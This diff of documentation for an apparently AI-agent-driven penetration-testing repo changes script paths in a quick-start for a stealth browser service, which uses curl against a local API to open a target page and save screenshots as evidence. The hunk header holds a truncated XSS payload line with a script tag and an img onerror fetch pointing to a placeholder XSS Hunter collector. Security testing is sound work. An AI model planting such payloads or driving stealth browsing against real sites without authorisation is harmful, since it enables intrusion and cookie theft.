@@ -371,7 +371,7 @@ Use `<script src=https://YOUR_XSS_HUNTER>` or `"><img src=x onerror=fetch('https
 **Quick start** (from the pentest-agents repo root):
 
 ```bash
-./tools/camofox_ctl.sh start
+$CLAUDE_PROJECT_DIR/tools/camofox_ctl.sh start
 TAB=$(curl -sS -X POST http://localhost:9377/tabs \
   -H 'Content-Type: application/json' \
   -d '{"userId":"hunter","sessionKey":"target1","url":"https://target.example.com"}' \
@@ -379,7 +379,7 @@ TAB=$(curl -sS -X POST http://localhost:9377/tabs \
 curl -sS "http://localhost:9377/tabs/$TAB/snapshot?userId=hunter" | jq -r .snapshot
 curl -sS "http://localhost:9377/tabs/$TAB/screenshot?userId=hunter&fullPage=true" \
   -o evidence/step_1_target.png
-./tools/camofox_ctl.sh stop
+$CLAUDE_PROJECT_DIR/tools/camofox_ctl.sh stop
 ```
 
 **Prefer dispatching** `browser-stealth-agent` via `Agent(subagent_type: "browser-stealth-agent", ...)` for any multi-step stealth interaction. It handles the lifecycle, tab management, and evidence capture conventions for you.
